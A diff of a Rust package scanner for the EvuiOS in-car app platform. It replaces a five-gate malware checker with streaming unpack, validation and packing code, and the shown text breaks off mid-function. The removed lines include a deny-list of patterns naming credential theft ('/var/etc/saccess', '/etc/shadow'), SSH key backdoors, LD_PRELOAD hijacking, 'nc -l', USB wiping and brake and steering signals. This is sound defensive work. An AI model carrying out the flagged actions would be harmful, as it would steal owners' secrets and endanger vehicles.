@@ -1,693 +1,862 @@
-//! `evuios-scanner`: On-device 5-Gate Secondary Malicious-Code & Security Verifier for EvuiOS.
+//! Unpacks a package into a folder of its own and looks through it. Nothing in there runs, or is
+//! installed, before somebody has decided that it should be.
 //!
-//! Every `.evpkg` (whether from official cloud, third-party community repo, USB, or phone QR drop)
-//! is inspected offline in memory / quarantine BEFORE installation:
-//! - Gate 1: Archive path-traversal, symlink/device-node rejection (`nosymfollow`), setuid, & zip-bomb guard
-//! - Gate 2: Shell / JS / HTML static malware & backdoor pattern audit (`/dev/nvme*`, `remount,rw`,
-//!           `/sys/kernel/security`, `/var/etc/saccess`, `authorized_keys`, `ptrace`, TeslaCam USB writes, fixed ports)
-//! - Gate 3: Native ELF64 `x86_64` `.dynsym` & string audit (blocks `ptrace`, `init_module`, `mount`, `reboot`, secret paths)
-//! - Gate 4: Manifest × Egress Domain Whitelist cross-check (prevents exfiltrating VIN/GPS to undeclared C2 servers)
-//! - Gate 5: Generates a tri-color Car-Screen Security Health Report (`SafeGreen` / `ConfirmYellow` / `BlockedRed`).
+//! This finds broken packages and obvious mistakes. It does not prove that an app is harmless; what
+//! an app can really do is limited while it runs, by its own origin, permissions and confirmations.
+//!
+//! A package may be as large as there is room for. So it is never in memory as a whole.
+
+pub mod code;
 
 use std::collections::BTreeSet;
-use std::io::Read;
-use std::path::Component;
+use std::fs::{self, File, Permissions};
+use std::io::{self, Read, Write};
+use std::os::unix::fs::PermissionsExt;
+use std::path::{Path, PathBuf};
 
-use evpkg_spec::{AppKind, Capability, EvpkgManifest};
+use evpkg_spec::{Cap, CarTable, Level, Manifest, is_safe_rel_path};
+use evuios_store::Draft;
+use flate2::Compression;
 use flate2::read::GzDecoder;
+use flate2::write::GzEncoder;
 use serde::{Deserialize, Serialize};
-use tar::{Archive, EntryType};
+use tar::{Archive, Builder, EntryType, Header};
 
-pub const MAX_PACKAGE_UNCOMPRESSED_BYTES: u64 = 64 * 1024 * 1024; // 64 MiB hard cap
-pub const MAX_ARCHIVE_FILES: usize = 512;
+/// All their names are in memory. Not a limit that any app should meet.
+pub const MAX_FILES: usize = 200_000;
+/// These are in memory as a whole when they are used.
+pub const MAX_PLUGIN_BYTES: u64 = 64 * 1024 * 1024;
+const MAX_MANIFEST_BYTES: u64 = 4 * 1024 * 1024;
+/// Text beyond this is not searched for hints.
+const MAX_TEXT_BYTES: u64 = 4 * 1024 * 1024;
+/// So many files of a module are named one by one.
+const NAMED: usize = 5;
+/// As much of a program as says what it was made for.
+const START: usize = 20;
+/// Above this, packing as small as possible takes longer than anybody wants to wait.
+const LARGE: u64 = 64 * 1024 * 1024;
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq, Serialize, Deserialize)]
 #[serde(rename_all = "snake_case")]
-pub enum ScanVerdict {
-    /// 🟢 All 5 local gates passed with zero high-sensitivity capabilities requiring manual warning.
-    SafeGreen,
-    /// 🟡 Passed malware checks, but requests Tier 1 body controls or Tier 2 privacy + whitelisted domains (owner must confirm).
-    ConfirmYellow,
-    /// 🔴 Malicious behavior, privilege escalation, undeclared network exfiltration, or archive violation detected -> HARD BLOCK.
-    BlockedRed,
-}
-
-#[derive(Clone, Copy, Debug, PartialEq, Eq, Serialize, Deserialize)]
-#[serde(rename_all = "snake_case")]
-pub enum FindingSeverity {
-    Info,
-    YellowNotice,
-    RedBlock,
+pub enum FindingLevel {
+    /// Cannot be installed.
+    Block,
+    /// The owner should know before installing.
+    Notice,
+    /// Only useful to the developer.
+    Hint,
 }
 
 #[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
-pub struct ScanFinding {
-    pub gate: u8,
-    pub severity: FindingSeverity,
-    pub file_path: String,
-    pub rule_id: String,
-    pub message_zh: String,
+pub struct Finding {
+    pub level: FindingLevel,
+    pub rule: String,
+    pub file: String,
+    pub message: String,
 }
 
-#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
-pub struct SecurityReport {
+#[derive(Clone, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct Report {
     pub app_id: String,
-    pub verdict: ScanVerdict,
-    pub inspected_files: usize,
-    pub total_uncompressed_bytes: u64,
-    pub tier1_body_disclosures: Vec<String>,
-    pub tier2_privacy_disclosures: Vec<String>,
-    pub approved_egress_domains: Vec<String>,
-    pub findings: Vec<ScanFinding>,
+    pub files: usize,
+    pub bytes: u64,
+    pub findings: Vec<Finding>,
 }
 
-/// Inspect a `.evpkg` (`tar.gz`) byte slice in memory through all 5 local security gates.
-pub fn scan_evpkg_archive_bytes(
-    tar_gz_bytes: &[u8],
-    is_official_publisher_key: bool,
-) -> Result<(EvpkgManifest, SecurityReport), String> {
-    let gz = GzDecoder::new(tar_gz_bytes);
-    let mut archive = Archive::new(gz);
+impl Report {
+    pub fn blocked(&self) -> bool {
+        self.findings.iter().any(|f| f.level == FindingLevel::Block)
+    }
 
-    let mut findings = Vec::new();
-    let mut manifest_opt: Option<EvpkgManifest> = None;
-    let mut text_files_to_scan: Vec<(String, String)> = Vec::new();
-    let mut elf_files_to_scan: Vec<(String, Vec<u8>)> = Vec::new();
-    let mut total_bytes = 0u64;
-    let mut file_count = 0usize;
+    pub fn refused(rule: &str, message: impl Into<String>) -> Self {
+        let mut r = Self::default();
+        r.add(FindingLevel::Block, rule, "", message);
+        r
+    }
 
-    let entries = archive.entries().map_err(|e| format!("tar decode error: {e}"))?;
-    for entry_res in entries {
-        let mut entry = entry_res.map_err(|e| format!("tar entry error: {e}"))?;
-        file_count += 1;
-        if file_count > MAX_ARCHIVE_FILES {
-            findings.push(ScanFinding {
-                gate: 1,
-                severity: FindingSeverity::RedBlock,
-                file_path: "<archive>".into(),
-                rule_id: "G1_FILE_COUNT_BOMB".into(),
-                message_zh: format!("包内文件数超过安全上限 ({MAX_ARCHIVE_FILES})"),
-            });
-            break;
+    pub fn first_reason(&self) -> &str {
+        self.findings.iter().find(|f| f.level == FindingLevel::Block).map_or("", |f| &f.message)
+    }
+
+    pub fn add(&mut self, level: FindingLevel, rule: &str, file: &str, message: impl Into<String>) {
+        self.findings.push(Finding { level, rule: rule.into(), file: file.into(), message: message.into() });
+    }
+}
+
+#[derive(Clone, Copy, Debug, Default)]
+pub struct Trust {
+    pub official: bool,
+}
+
+/// One file of a package.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Entry {
+    pub path: String,
+    pub size: u64,
+    start: Vec<u8>,
+}
+
+/// What came out of a package. The folder goes when this does, unless somebody has moved it away.
+#[derive(Debug)]
+pub struct Package {
+    pub manifest: Manifest,
+    pub files: Vec<Entry>,
+    pub report: Report,
+    folder: Draft,
+}
+
+impl Package {
+    /// Where the files are.
+    pub fn dir(&self) -> PathBuf {
+        self.folder.path().join(FILES)
+    }
+
+    pub fn has(&self, path: &str) -> bool {
+        self.files.iter().any(|f| f.path == path)
+    }
+
+    /// A file that is to be looked at as a whole. `None` when it is not there, or longer than that.
+    pub fn read(&self, path: &str, most: u64) -> Option<Vec<u8>> {
+        let f = self.files.iter().find(|f| f.path == path && f.size <= most)?;
+        fs::read(self.dir().join(&f.path)).ok()
+    }
+}
+
+const FILES: &str = "files";
+
+/// Asked before so many more bytes are written. `Err` says why there is no room for them.
+pub type Room<'a> = &'a mut dyn FnMut(u64) -> Result<(), String>;
+
+/// `beside`: in here it gets a folder of its own. `Err` when the archive or manifest cannot be read at
+/// all; otherwise see [`Report::blocked`].
+pub fn inspect(packed: impl Read, beside: &Path, trust: Trust, room: Room<'_>) -> Result<Package, Box<Report>> {
+    let refuse = |rule: &str, msg: String| Box::new(Report::refused(rule, msg));
+    let folder = Draft::new(beside).map_err(|e| refuse("not_written", format!("写入失败：{e}")))?;
+    let dir = folder.path().join(FILES);
+    let files = unpack(packed, &dir, room).map_err(|(rule, e)| refuse(rule, e))?;
+    let Some(own) = files.iter().find(|f| f.path == "evpkg.json") else {
+        return Err(refuse("no_manifest", "包里没有 evpkg.json".into()));
+    };
+    if own.size > MAX_MANIFEST_BYTES {
+        return Err(refuse("bad_manifest", format!("evpkg.json 超过 {} MB", MAX_MANIFEST_BYTES >> 20)));
+    }
+    let raw = &fs::read(dir.join("evpkg.json")).map_err(|e| refuse("not_written", format!("读取失败：{e}")))?;
+    let manifest = Manifest::parse(raw).map_err(|e| refuse("bad_manifest", e.to_string()))?;
+    let mut report = Report { app_id: manifest.app_id.clone(), files: files.len(), bytes: files.iter().map(|f| f.size).sum(), findings: Vec::new() };
+    if let Err(e) = manifest.validate(trust.official, &evuios_api::rules::check) {
+        report.add(FindingLevel::Block, "bad_manifest", "evpkg.json", e.to_string());
+    }
+    for w in serde_json::from_slice(raw).map(|v| Manifest::warnings(&v)).unwrap_or_default() {
+        report.add(FindingLevel::Hint, "manifest_hint", "evpkg.json", w);
+    }
+    for p in manifest.automations.iter().flat_map(evuios_api::shape::rule_problems) {
+        report.add(FindingLevel::Hint, "rule_params", "evpkg.json", p.text);
+    }
+    for f in files.iter().filter(|f| started(&manifest).any(|s| *s == f.path)) {
+        fs::set_permissions(dir.join(&f.path), Permissions::from_mode(0o755)).map_err(|e| refuse("not_written", format!("写入失败：{e}")))?;
+    }
+    check_references(&manifest, &files, &mut report);
+    check_module(&manifest, &files, &dir, &mut report);
+    check_programs(&manifest, &files, &dir, &mut report);
+    if manifest.is_theme_only() && files.iter().any(|f| f.path != "evpkg.json" && !is_image(&f.path)) {
+        report.add(FindingLevel::Block, "theme_with_code", "", "主题包只能包含 evpkg.json 和图片");
+    }
+    describe_permissions(&manifest, &mut report);
+    if manifest.ui.is_some() {
+        hint_undeclared_hosts(&manifest, &files, &dir, &mut report);
+    }
+    Ok(Package { manifest, files, report, folder })
+}
+
+/// Which rule was broken, and how.
+type Refusal = (&'static str, String);
+
+fn unpack(packed: impl Read, into: &Path, room: Room<'_>) -> Result<Vec<Entry>, Refusal> {
+    let bad = |e: String| ("bad_archive", e);
+    let unreadable = |e: io::Error| bad(format!("无法解压：{e}"));
+    let not_written = |e: io::Error| ("not_written", format!("写入失败：{e}"));
+    let mut archive = Archive::new(GzDecoder::new(io::BufReader::with_capacity(BLOCK, packed)));
+    let (mut out, mut names, mut buf) = (Vec::new(), BTreeSet::new(), vec![0; BLOCK]);
+    fs::create_dir_all(into).map_err(not_written)?;
+    for entry in archive.entries().map_err(unreadable)? {
+        let mut entry = entry.map_err(unreadable)?;
+        let path = String::from_utf8(entry.path_bytes().into_owned()).map_err(|_| bad("文件名必须是 UTF-8".into()))?;
+        let path = path.strip_prefix("./").unwrap_or(&path).to_owned();
+        match entry.header().entry_type() {
+            EntryType::Directory => continue,
+            EntryType::Regular => {}
+            // Written by macOS and GNU tar next to long names; carries no file.
+            EntryType::XHeader | EntryType::XGlobalHeader => continue,
+            _ => return Err(bad(format!("'{path}' 是链接或特殊文件，不允许放进应用包"))),
         }
-
-        let path_cow = entry.path().map_err(|e| format!("invalid path: {e}"))?;
-        let rel_path = path_cow.to_string_lossy().into_owned();
-
-        // Gate 1A: Path traversal & absolute path check
-        if rel_path.starts_with('/')
-            || rel_path.contains('\0')
-            || path_cow
-                .components()
-                .any(|c| matches!(c, Component::ParentDir | Component::RootDir | Component::Prefix(_)))
-        {
-            findings.push(ScanFinding {
-                gate: 1,
-                severity: FindingSeverity::RedBlock,
-                file_path: rel_path.clone(),
-                rule_id: "G1_PATH_TRAVERSAL".into(),
-                message_zh: "检测到 ../ 路径穿越或绝对路径逃逸企图".into(),
-            });
-            continue;
+        if !is_safe_rel_path(&path) {
+            return Err(bad(format!("路径 '{path}' 无效")));
         }
+        if !names.insert(path.clone()) {
+            return Err(bad(format!("'{path}' 在包里出现了两次")));
+        }
+        if names.len() > MAX_FILES {
+            return Err(bad(format!("文件超过 {MAX_FILES} 个")));
+        }
+        // Exactly so many follow, or the archive is broken.
+        let size = entry.size();
+        room(size).map_err(|why| ("no_room", why))?;
+        let to = into.join(&path);
+        let made = fs::create_dir_all(to.parent().unwrap_or(into)).and_then(|()| File::options().write(true).create_new(true).open(&to));
+        let mut file = made.map_err(|e| match e.kind() {
+            // One name is a file and the folder of another, or this system takes two names for the same.
+            io::ErrorKind::AlreadyExists | io::ErrorKind::NotADirectory => bad(format!("'{path}' 和包里的另一个文件冲突")),
+            _ => not_written(e),
+        })?;
+        let mut start = Vec::new();
+        loop {
+            let n = match entry.read(&mut buf) {
+                Ok(0) => break,
+                Ok(n) => n,
+                Err(e) if e.kind() == io::ErrorKind::Interrupted => continue,
+                Err(e) => return Err(bad(format!("无法解压 '{path}'：{e}"))),
+            };
+            start.extend(&buf[..n.min(START - start.len())]);
+            file.write_all(&buf[..n]).map_err(not_written)?;
+        }
+        if is_program(&path, &start, size) {
+            file.set_permissions(Permissions::from_mode(0o755)).map_err(not_written)?;
+        }
+        out.push(Entry { path, size, start });
+    }
+    Ok(out)
+}
 
-        // Gate 1B: Forbid symlinks, hardlinks, device nodes (`nosymfollow` + sandbox escape prevention)
-        let entry_type = entry.header().entry_type();
-        match entry_type {
-            EntryType::Regular | EntryType::Directory => {}
-            other => {
-                findings.push(ScanFinding {
-                    gate: 1,
-                    severity: FindingSeverity::RedBlock,
-                    file_path: rel_path.clone(),
-                    rule_id: "G1_FORBIDDEN_FILE_TYPE".into(),
-                    message_zh: format!("禁止包内包含软硬链接或特殊设备节点 ({other:?})"),
-                });
+const BLOCK: usize = 128 * 1024;
+
+/// What goes into a package.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub enum Content {
+    Bytes(Vec<u8>),
+    File(PathBuf),
+}
+
+impl Content {
+    pub fn read(&self) -> io::Result<Vec<u8>> {
+        match self {
+            Self::Bytes(b) => Ok(b.clone()),
+            Self::File(p) => fs::read(p),
+        }
+    }
+
+    fn size(&self) -> io::Result<u64> {
+        Ok(match self {
+            Self::Bytes(b) => b.len() as u64,
+            Self::File(p) => fs::metadata(p)?.len(),
+        })
+    }
+}
+
+/// The same input always gives the same bytes, so a signature can be checked by rebuilding.
+pub fn pack_into<W: Write>(files: &[(String, Content)], out: W) -> io::Result<W> {
+    let mut sorted = files.iter().map(|(p, c)| Ok((p, c, c.size()?))).collect::<io::Result<Vec<_>>>()?;
+    sorted.sort_by(|a, b| a.0.cmp(b.0));
+    let large = sorted.iter().map(|(.., n)| n).sum::<u64>() > LARGE;
+    let mut tar = Builder::new(GzEncoder::new(out, if large { Compression::default() } else { Compression::best() }));
+    for (path, content, size) in sorted {
+        let mut h = Header::new_gnu();
+        h.set_size(size);
+        h.set_mode(0o644);
+        h.set_mtime(0);
+        h.set_cksum();
+        match content {
+            Content::Bytes(b) => tar.append_data(&mut h, path, b.as_slice())?,
+            Content::File(p) => {
+                let mut f = File::open(p)?.take(size);
+                tar.append_data(&mut h, path, &mut f)?;
+                if f.limit() > 0 {
+                    return Err(io::Error::other(format!("{} 在打包时变短了", p.display())));
+                }
+            }
+        }
+    }
+    let mut gz = tar.into_inner()?;
+    gz.flush()?;
+    gz.finish()
+}
+
+/// The same in memory, for small ones.
+pub fn pack(files: &[(String, Vec<u8>)]) -> io::Result<Vec<u8>> {
+    let all: Vec<_> = files.iter().map(|(p, b)| (p.clone(), Content::Bytes(b.clone()))).collect();
+    pack_into(&all, Vec::new())
+}
+
+/// Where a developer writes what else is not for the car, one thing in a line, as for Git.
+const IGNORE: &str = ".evpkgignore";
+
+struct Ignore(Vec<Vec<String>>);
+
+impl Ignore {
+    fn read(dir: &Path) -> Result<Self, String> {
+        let text = match fs::read_to_string(dir.join(IGNORE)) {
+            Ok(t) => t,
+            Err(e) if e.kind() == io::ErrorKind::NotFound => String::new(),
+            Err(e) => return Err(format!("读取 {IGNORE} 失败：{e}")),
+        };
+        let mut all = Vec::new();
+        for (i, line) in text.lines().map(str::trim).enumerate().filter(|(_, l)| !l.is_empty() && !l.starts_with('#')) {
+            // It would be packed all the same, and nobody would notice.
+            if line.contains("**") || line.contains(['?', '[', '\\']) || line.starts_with('!') {
+                return Err(format!("{IGNORE} 第 {} 行“{line}”：只能写名字、路径和代替一段名字的 *", i + 1));
+            }
+            // Without a slash inside it is a name that may be anywhere.
+            let path = line.trim_end_matches('/');
+            let anywhere = (!path.contains('/')).then(String::new);
+            all.push(anywhere.into_iter().chain(path.trim_start_matches('/').split('/').map(str::to_owned)).collect());
+        }
+        Ok(Self(all))
+    }
+
+    fn has(&self, path: &str) -> bool {
+        let at: Vec<&str> = path.split('/').collect();
+        self.0.iter().any(|rule| match rule.as_slice() {
+            [first, name] if first.is_empty() => fits(name, at[at.len() - 1]),
+            rule => rule.len() == at.len() && rule.iter().zip(&at).all(|(r, name)| fits(r, name)),
+        })
+    }
+}
+
+/// `*` stands for any number of letters.
+fn fits(rule: &str, name: &str) -> bool {
+    let Some((first, rest)) = rule.split_once('*') else { return rule == name };
+    let Some(mut name) = name.strip_prefix(first) else { return false };
+    let mut parts: Vec<&str> = rest.split('*').collect();
+    let last = parts.pop().unwrap_or_default();
+    for p in parts {
+        let Some(i) = name.find(p) else { return false };
+        name = &name[i + p.len()..];
+    }
+    name.ends_with(last)
+}
+
+/// What of a project folder belongs into the package. Sources, tools and hidden files stay behind.
+pub fn list_folder(dir: &Path) -> Result<Vec<(String, Content)>, String> {
+    fn walk(dir: &Path, prefix: &str, ignore: &Ignore, out: &mut Vec<(String, Content)>) -> io::Result<()> {
+        for e in fs::read_dir(dir)? {
+            let e = e?;
+            let name = e.file_name().to_string_lossy().into_owned();
+            let kind = e.file_type()?;
+            let top = prefix.is_empty();
+            let tool = matches!(name.as_str(), "node_modules" | "target" | "dist" | "tests" | "package.json" | "package-lock.json" | "tsconfig.json" | "README.md");
+            if name.starts_with('.') || (top && tool) || name.ends_with(".evpkg") || name.ends_with(".sig.json") || ignore.has(&format!("{prefix}{name}")) {
                 continue;
             }
+            if kind.is_dir() {
+                // The source of a plugin; only the compiled module belongs into the package.
+                if !(top && (e.path().join("Cargo.toml").exists() || name == "src")) {
+                    walk(&e.path(), &format!("{prefix}{name}/"), ignore, out)?;
+                }
+            } else if kind.is_file() {
+                out.push((format!("{prefix}{name}"), Content::File(e.path())));
+            }
+            if out.len() > MAX_FILES {
+                return Err(io::Error::other(format!("文件超过 {MAX_FILES} 个")));
+            }
         }
+        Ok(())
+    }
+    if !dir.join("evpkg.json").is_file() {
+        return Err(format!("{} 里没有 evpkg.json", dir.display()));
+    }
+    let mut files = Vec::new();
+    walk(dir, "", &Ignore::read(dir)?, &mut files).map_err(|e| format!("读取 {} 失败：{e}", dir.display()))?;
+    Ok(files)
+}
 
-        // Gate 1C: Forbid setuid / setgid bits
-        if let Ok(mode) = entry.header().mode()
-            && (mode & 0o6000) != 0
-        {
-            findings.push(ScanFinding {
-                gate: 1,
-                severity: FindingSeverity::RedBlock,
-                file_path: rel_path.clone(),
-                rule_id: "G1_SETUID_FORBIDDEN".into(),
-                message_zh: "检测到非法 setuid/setgid 提权属性位".into(),
-            });
+fn is_image(p: &str) -> bool {
+    matches!(p.rsplit_once('.').map(|(_, e)| e.to_ascii_lowercase()).as_deref(), Some("png" | "jpg" | "jpeg" | "webp" | "svg"))
+}
+
+fn check_references(m: &Manifest, files: &[Entry], report: &mut Report) {
+    let find = |p: &str| files.iter().find(|f| f.path == p);
+    let mut need = |field: &str, path: String| {
+        if find(&path).is_none() {
+            report.add(FindingLevel::Block, "missing_file", &path, format!("{field} 指向的文件 {path} 不在包里"));
         }
-
-        if entry_type == EntryType::Directory {
-            continue;
-        }
-
-        let declared_size = entry.header().size().unwrap_or(0);
-        total_bytes = total_bytes.saturating_add(declared_size);
-        if total_bytes > MAX_PACKAGE_UNCOMPRESSED_BYTES {
-            findings.push(ScanFinding {
-                gate: 1,
-                severity: FindingSeverity::RedBlock,
-                file_path: rel_path.clone(),
-                rule_id: "G1_DECOMPRESS_BOMB".into(),
-                message_zh: "解压总体积超过 64 MiB 安全配额".into(),
-            });
-            break;
-        }
-
-        let mut buf = Vec::new();
-        (&mut entry)
-            .take(MAX_PACKAGE_UNCOMPRESSED_BYTES + 1)
-            .read_to_end(&mut buf)
-            .map_err(|e| format!("read entry '{rel_path}': {e}"))?;
-        if buf.len() as u64 > MAX_PACKAGE_UNCOMPRESSED_BYTES {
-            findings.push(ScanFinding {
-                gate: 1,
-                severity: FindingSeverity::RedBlock,
-                file_path: rel_path.clone(),
-                rule_id: "G1_STREAM_SIZE_BOMB".into(),
-                message_zh: "单文件实际流大小超出安全上限".into(),
-            });
-            break;
-        }
-
-        let clean_rel = rel_path.trim_start_matches("./");
-        if clean_rel == "evpkg.json" {
-            let parsed: EvpkgManifest = serde_json::from_slice(&buf)
-                .map_err(|e| format!("malformed evpkg.json: {e}"))?;
-            manifest_opt = Some(parsed);
-        } else if buf.starts_with(b"\x7fELF") {
-            elf_files_to_scan.push((clean_rel.to_owned(), buf));
-        } else {
-            // Scan raw bytes of EVERY non-ELF file (closes bypass via extensionless `bin/service` shebang
-            // scripts or binary-padded scripts smuggling `/var/etc/saccess`!).
-            scan_raw_bytes_for_forbidden_secrets(clean_rel, &buf, &mut findings);
-            if let Ok(text) = String::from_utf8(buf) {
-                text_files_to_scan.push((clean_rel.to_owned(), text));
+    };
+    // A program that answers the page may just as well make it.
+    if let Some(ui) = m.ui.as_ref().filter(|_| m.native.as_ref().is_none_or(|n| n.port.is_none())) {
+        need("ui.entry", format!("http/{}", ui.entry));
+    }
+    if let Some(p) = &m.plugin {
+        need("plugin.module", p.module.clone());
+    }
+    if let Some(n) = &m.native {
+        need("native.service", n.service.clone());
+    }
+    if let Some(c) = &m.cleanup {
+        need("cleanup", c.clone());
+    }
+    if let Some(x) = &m.module {
+        for (field, p) in [("module.prepare", &x.prepare), ("module.start", &x.start), ("module.stop", &x.stop), ("module.car_table", &x.car_table)] {
+            if let Some(p) = p {
+                need(field, p.clone());
             }
         }
     }
-
-    let manifest = manifest_opt.ok_or_else(|| "missing required evpkg.json at package root".to_owned())?;
-
-    // Gate 4A: Manifest schema, namespace spoofing, and privacy × egress whitelist rule
-    if let Err(spec_err) = manifest.validate(is_official_publisher_key) {
-        findings.push(ScanFinding {
-            gate: 4,
-            severity: FindingSeverity::RedBlock,
-            file_path: "evpkg.json".into(),
-            rule_id: "G4_MANIFEST_POLICY".into(),
-            message_zh: spec_err.to_string(),
-        });
+    if let Some(i) = &m.icon {
+        need("icon", i.clone());
     }
-    if manifest.kind == AppKind::Theme {
-        let has_exec = !elf_files_to_scan.is_empty()
-            || text_files_to_scan
-                .iter()
-                .any(|(p, _)| p.starts_with("bin/") || p.starts_with("scripts/") || p.ends_with(".sh") || p.ends_with(".js"));
-        if has_exec {
-            findings.push(ScanFinding {
-                gate: 4,
-                severity: FindingSeverity::RedBlock,
-                file_path: "evpkg.json".into(),
-                rule_id: "G4_THEME_NO_CODE".into(),
-                message_zh: "主题包严禁包含任何可执行程序或脚本代码".into(),
-            });
-        }
+    for s in &m.store.screenshots {
+        need("store.screenshots", s.clone());
     }
-
-    // Gate 2: Static malware & dangerous pattern scan on scripts / JS / HTML
-    let allowed_domains: BTreeSet<String> = manifest
-        .egress_domains
-        .iter()
-        .map(|d| d.to_ascii_lowercase())
-        .collect();
-    let has_internet_cap = manifest.capabilities.contains(&Capability::NetInternet);
-    let requests_privacy = manifest.capabilities.iter().any(|c| c.is_tier2_privacy());
-
-    for (path, content) in &text_files_to_scan {
-        scan_text_for_malicious_patterns(
-            path,
-            content,
-            has_internet_cap,
-            requests_privacy,
-            &allowed_domains,
-            &mut findings,
-        );
-    }
-
-    // Gate 3: Native ELF64 binary `.dynsym` & embedded secret-path audit
-    for (path, elf_bytes) in &elf_files_to_scan {
-        scan_elf64_binary(path, elf_bytes, &mut findings);
-    }
-
-    // Gate 5: Build Tri-Color Owner Health Report
-    let mut tier1_disclosures = Vec::new();
-    let mut tier2_disclosures = Vec::new();
-    for cap in &manifest.capabilities {
-        if cap.is_tier1_body_control() {
-            tier1_disclosures.push(describe_capability_zh(*cap));
-        } else if cap.is_tier2_privacy() {
-            tier2_disclosures.push(describe_capability_zh(*cap));
-        }
-    }
-
-    if !tier1_disclosures.is_empty() {
-        findings.push(ScanFinding {
-            gate: 5,
-            severity: FindingSeverity::YellowNotice,
-            file_path: "evpkg.json".into(),
-            rule_id: "G5_TIER1_BODY_DISCLOSURE".into(),
-            message_zh: format!(
-                "申请车身舒适/门窗控制权限（{}），运行时强制受 P 驻车挡 + 0 车速联锁保护",
-                tier1_disclosures.join("、")
-            ),
-        });
-    }
-    if !tier2_disclosures.is_empty() {
-        findings.push(ScanFinding {
-            gate: 5,
-            severity: FindingSeverity::YellowNotice,
-            file_path: "evpkg.json".into(),
-            rule_id: "G5_TIER2_PRIVACY_DISCLOSURE".into(),
-            message_zh: format!(
-                "申请车主敏感隐私数据（{}），支持动态拒绝并返回脱敏虚拟值",
-                tier2_disclosures.join("、")
-            ),
-        });
-    }
-
-    let has_red = findings.iter().any(|f| f.severity == FindingSeverity::RedBlock);
-    let has_yellow = findings.iter().any(|f| f.severity == FindingSeverity::YellowNotice);
-    let verdict = if has_red {
-        ScanVerdict::BlockedRed
-    } else if has_yellow || !is_official_publisher_key {
-        ScanVerdict::ConfirmYellow
-    } else {
-        ScanVerdict::SafeGreen
-    };
-
-    let report = SecurityReport {
-        app_id: manifest.app_id.clone(),
-        verdict,
-        inspected_files: file_count,
-        total_uncompressed_bytes: total_bytes,
-        tier1_body_disclosures: tier1_disclosures,
-        tier2_privacy_disclosures: tier2_disclosures,
-        approved_egress_domains: manifest.egress_domains.clone(),
-        findings,
-    };
-    Ok((manifest, report))
-}
-
-fn scan_raw_bytes_for_forbidden_secrets(path: &str, data: &[u8], findings: &mut Vec<ScanFinding>) {
-    for &(needle, rule_id, desc) in &[
-        (&b"/var/etc/saccess"[..], "G2_RAW_TOKEN_THEFT", "文件字节流暗藏原车云端认证凭证路径 /var/etc/saccess"),
-        (&b"/sys/kernel/security/"[..], "G2_RAW_LSM_BYPASS", "文件字节流暗藏内核安全控制路径 /sys/kernel/security/"),
-        (&b"remount,rw"[..], "G2_RAW_ROOTFS_REMOUNT", "文件字节流暗藏只读根分区重挂载指令 remount,rw"),
-    ] {
-        if data.windows(needle.len()).any(|w| w == needle) {
-            findings.push(ScanFinding {
-                gate: 2,
-                severity: FindingSeverity::RedBlock,
-                file_path: path.to_owned(),
-                rule_id: rule_id.to_owned(),
-                message_zh: desc.to_owned(),
-            });
-        }
-    }
-}
-
-fn scan_text_for_malicious_patterns(
-    path: &str,
-    content: &str,
-    has_internet_cap: bool,
-    requests_privacy: bool,
-    allowed_domains: &BTreeSet<String>,
-    findings: &mut Vec<ScanFinding>,
-) {
-    const RED_PATTERNS: &[(&str, &str, &str)] = &[
-        ("remount,rw", "G2_ROOTFS_REMOUNT", "严禁尝试重新挂载改写只读根分区 /"),
-        ("/dev/nvme", "G2_RAW_BLOCK_DEVICE", "严禁直接读写车机底层 NVMe 分区设备"),
-        ("/dev/mapper/", "G2_DM_CRYPT_ACCESS", "严禁直接操作加密逻辑卷设备"),
-        ("mkfs.", "G2_FORMAT_FS", "检测到危险的磁盘格式化指令"),
-        ("/sys/kernel/security/", "G2_LSM_BYPASS", "严禁修改或关闭内核 XPin / AppArmor 安全模块"),
-        ("/var/etc/saccess", "G2_TESLA_TOKEN_THEFT", "严禁读取特斯拉原车云端认证密钥 (saccess)"),
-        ("authorized_keys", "G2_SSH_BACKDOOR", "严禁篡改系统 SSH 公钥后门"),
-        ("/etc/shadow", "G2_SHADOW_READ", "严禁读取系统账户哈希文件"),
-        ("ptrace", "G2_PTRACE_INJECT", "严禁第三方模块对宿主进程执行 ptrace 注入"),
-        ("LD_PRELOAD=", "G2_LD_PRELOAD_HIJACK", "严禁设置全局 LD_PRELOAD 劫持系统进程"),
-        (">/mnt/usb", "G2_TESLACAM_USB_WRITE", "严禁向行车记录仪/哨兵 U 盘写入数据"),
-        ("> /mnt/usb", "G2_TESLACAM_USB_WRITE", "严禁向行车记录仪/哨兵 U 盘写入数据"),
-        ("rm -rf /mnt/usb", "G2_TESLACAM_USB_WIPE", "严禁删除外接 U 盘文件"),
-        ("DAS_steeringControl", "G2_TIER0_CHASSIS", "严禁触碰底盘转向控制信号 (Tier 0 禁区)"),
-        ("ESP_brakeTorque", "G2_TIER0_CHASSIS", "严禁触碰底盘制动控制信号 (Tier 0 禁区)"),
-        ("sv restart qtcar", "G2_QTCAR_RESTART_FORBIDDEN", "严禁第三方插件黑屏重启原车 QtCar 进程"),
-        ("killall QtCar", "G2_QTCAR_RESTART_FORBIDDEN", "严禁第三方插件强杀原车 QtCar 进程"),
-        ("pkill -9 QtCar", "G2_QTCAR_RESTART_FORBIDDEN", "严禁第三方插件强杀原车 QtCar 进程"),
-    ];
-
-    for &(needle, rule_id, reason) in RED_PATTERNS {
-        if content.contains(needle) {
-            findings.push(ScanFinding {
-                gate: 2,
-                severity: FindingSeverity::RedBlock,
-                file_path: path.to_owned(),
-                rule_id: rule_id.to_owned(),
-                message_zh: reason.to_owned(),
-            });
-        }
-    }
-
-    // Check companion scripts for hardcoded TCP bind ports (must use private `service.sock`!)
-    if (path.starts_with("service/") || path.starts_with("bin/") || path.starts_with("scripts/") || path.ends_with(".sh"))
-        && (content.contains("0.0.0.0:") || content.contains("--port ") || content.contains("nc -l"))
+    if let Some(p) = &m.plugin
+        && let Some(wasm) = find(&p.module)
     {
-        findings.push(ScanFinding {
-            gate: 2,
-            severity: FindingSeverity::RedBlock,
-            file_path: path.to_owned(),
-            rule_id: "G2_FIXED_TCP_PORT".into(),
-            message_zh: "伴生服务禁止绑定固定 TCP 端口（防模块端口冲突），必须监听私有 Unix Socket (service.sock)".into(),
-        });
-    }
-
-    // Extract external URLs (`https://host` / `http://host` / `wss://host` / `ws://host`)
